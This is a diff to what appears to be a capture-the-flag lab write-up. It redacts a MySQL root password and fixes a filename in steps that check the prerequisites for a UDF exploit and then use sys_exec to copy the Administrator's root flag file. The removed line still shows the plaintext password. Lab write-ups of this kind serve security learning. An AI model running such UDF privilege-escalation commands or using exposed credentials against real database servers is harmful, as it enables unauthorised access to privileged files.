@@ -526,7 +526,7 @@ Local enumeration confirms that directories like `\ProgramData` are worth checki
 
 > Validating the prerequisites
 ```bash
-C:\>echo [GATE 1] Service Context & sc qc MySQL80 & echo. & echo [GATE 2] MySQL Architecture & C:\MySQL\bin\mysql.exe -u root -pHTB@irw4ys_DB!2026 -e "SELECT @@version, @@version_compile_machine, @@plugin_dir;" & echo. & echo [GATE 3] ACL Plugin Dir & icacls "C:\MySQL\lib\plugin"
+C:\>echo [GATE 1] Service Context & sc qc MySQL80 & echo. & echo [GATE 2] MySQL Architecture & C:\MySQL\bin\mysql.exe -u root -p<redacted> -e "SELECT @@version, @@version_compile_machine, @@plugin_dir;" & echo. & echo [GATE 3] ACL Plugin Dir & icacls "C:\MySQL\lib\plugin"
 ```
 - This checks every prerequisite the UDF exploit needs.
 
@@ -720,7 +720,7 @@ mysql: [Warning] Using a password on the command line interface can be insecure.
 sys_exec('type C:\\Users\\Administrator\\Desktop\\root.txt > C:\\Temp\\root.txt')
 0
 
-C:\Temp>type C:\Temp\root_flag.txt
+C:\Temp>type C:\Temp\root.txt
 type C:\Temp\root.txt
 <redacted>
 ```
